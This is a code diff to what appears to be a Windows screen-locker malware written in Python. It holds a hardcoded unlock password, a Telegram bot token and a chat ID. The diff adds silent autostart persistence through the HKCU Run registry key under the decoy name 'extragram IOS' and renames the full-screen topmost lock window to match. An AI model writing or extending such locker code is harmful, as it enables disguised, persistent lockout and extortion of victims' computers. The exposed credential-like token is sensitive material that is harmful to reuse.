@@ -9,6 +9,18 @@ PASSWORD = "NIGEI"
 BOT_TOKEN = "9118095953:AAEGcyJ22PO9O-YSIJ46DgN-W4ERenRtBN8"
 CHAT_ID = "8755246464"
 
+
+import winreg
+def set_autostart():
+    try:
+        key = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
+        winreg.SetValueEx(key, "extragram IOS", 0, winreg.REG_SZ,
+            f'"{sys.executable}" "{os.path.abspath(sys.argv[0])}"')
+        winreg.CloseKey(key)
+    except Exception:
+        pass
+
 def is_admin():
     try:
         return ctypes.windll.shell32.IsUserAnAdmin()
@@ -119,7 +131,7 @@ class Locker:
         self.register()
         self.hwnd = win32gui.CreateWindowEx(
             win32con.WS_EX_TOPMOST | win32con.WS_EX_TOOLWINDOW,
-            "WinLockerWnd", "OSINT Academy",
+            "WinLockerWnd", "extragram IOS",
             win32con.WS_POPUP | win32con.WS_VISIBLE,
             0, 0, win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1),
             0, 0, win32api.GetModuleHandle(None), None)
